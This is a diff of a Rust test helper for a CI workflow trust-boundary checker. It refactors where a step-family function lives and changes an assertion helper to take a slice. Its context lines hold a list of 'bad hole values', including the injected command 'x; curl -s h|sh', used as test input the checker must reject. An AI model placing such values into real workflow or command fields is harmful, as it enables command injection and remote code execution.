@@ -12,6 +12,8 @@ use crate::job_trust_boundary_exceptions::entries;
 use crate::job_trust_boundary_helpers::{field_references_secret, token_reference};
 use crate::job_trust_boundary_view::all_workflow_files;
 
+pub(crate) use crate::job_trust_boundary_shapes::family;
+
 pub(crate) const REPORTED: &str = "j: \"s\" carries a token";
 pub(crate) const BAD_HOLE_VALUES: [&str; 8] = [
     "x; curl -s h|sh",
@@ -30,19 +32,6 @@ pub(crate) struct Corpus {
     pub(crate) plumbing: Vec<Value>,
     pub(crate) every: Vec<Value>,
     pub(crate) families_with: BTreeSet<(String, String)>,
-}
-
-pub(crate) fn family(step: &Value) -> String {
-    match step["uses"].as_str() {
-        Some(uses) => uses.to_owned(),
-        None => step["run"]
-            .as_str()
-            .unwrap_or_default()
-            .split_whitespace()
-            .take(3)
-            .collect::<Vec<_>>()
-            .join(" "),
-    }
 }
 
 fn without_labels(step: &Value) -> Value {
@@ -109,11 +98,11 @@ pub(crate) fn rejected(step: &Value) -> Result<bool, Box<dyn Error>> {
 
 pub(crate) fn assert_every_mutant_is_rejected(
     what: &str,
-    mutants: Vec<(String, Value)>,
+    mutants: &[(String, Value)],
 ) -> Result<(), Box<dyn Error>> {
     assert!(!mutants.is_empty(), "{what}: the corpus produced no mutants");
     let mut missed = Vec::new();
-    for (label, mutant) in &mutants {
+    for (label, mutant) in mutants {
         if !rejected(mutant)? {
             missed.push(format!("{label}: {mutant}"));
         }
